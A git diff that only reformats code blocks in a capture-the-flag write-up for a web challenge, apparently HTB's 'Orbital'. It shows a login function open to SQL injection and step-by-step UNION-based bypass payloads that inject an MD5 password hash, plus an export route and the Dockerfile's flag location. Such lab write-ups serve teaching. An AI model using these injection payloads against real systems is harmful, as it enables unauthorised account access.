@@ -34,7 +34,6 @@ The first interesting thing that I seen was in the database.py file.
 ### Identifying the first vulnerability SQL Injection
 
 ```python
-
 def login(username, password):
     # I don't think it's not possible to bypass login because I'm verifying the password later.
     user = query(f'SELECT username, password FROM users WHERE username = "{username}"', one=True)
@@ -60,7 +59,6 @@ First, let's make the application print some extra information so that we can bu
 We'll  change the login function like this:
 
 ```python
-
 def login(username, password):
     # I don't think it's not possible to bypass login because I'm verifying the password later.
     print('----')
@@ -84,14 +82,12 @@ def login(username, password):
 In order to make the output of those print statements visible, we also have to modify supervisord.conf
 
 For that, we change this line
-```python
-
+```shell
 command=python /app/run.py
 ```
 
 Into this 
-```python
-
+```shell
 command=python -u /app/run.py
 ```
 
@@ -114,7 +110,6 @@ However, ignoring that information will lead to building a more robust attack ve
 First, we'll use this simple query
 
 ```sql
-
 test" OR 1=1#--
 ```
 
@@ -125,7 +120,6 @@ For that, we add an UNION to the query and append our own data.
 The real data from the database will still come first, but we can add 'ORDER BY username DESC' to sort the returned data and make our injected result be the first one.
 
 ```sql
-
 test" OR 1=1 UNION SELECT "test","test" ORDER BY username DESC#--
 ```
 
@@ -136,7 +130,6 @@ Success!
 Now we'll need to replace the second injected "test" with the MD5 value of "test" (since that's what I used as my password here).  
 
 ```sql
-
 test" OR 1=1 UNION SELECT "test","098f6bcd4621d373cade4e832627b4f6" ORDER BY username DESC#--
 ```
 <img src="/assets/img/HTB_Cyber_Apocalypse_2023/web_orbital/injection_2.png" alt="Injection 2" class="center-image" />
@@ -152,7 +145,6 @@ The flag isn't right on this page, so we have to keep looking.
 In the routes.py file we see the following code
 
 ```python
-
 @api.route('/export', methods=['POST'])
 @isAuthenticated
 def exportFile():
@@ -186,7 +178,6 @@ First, we have to find out where we can find the flag in the container.
 In the dockerfile, we can see the following lines.  
 
 ```docker
-
 # copy flag
 COPY flag.txt /signal_sleuth_firmware
 COPY files /communications/
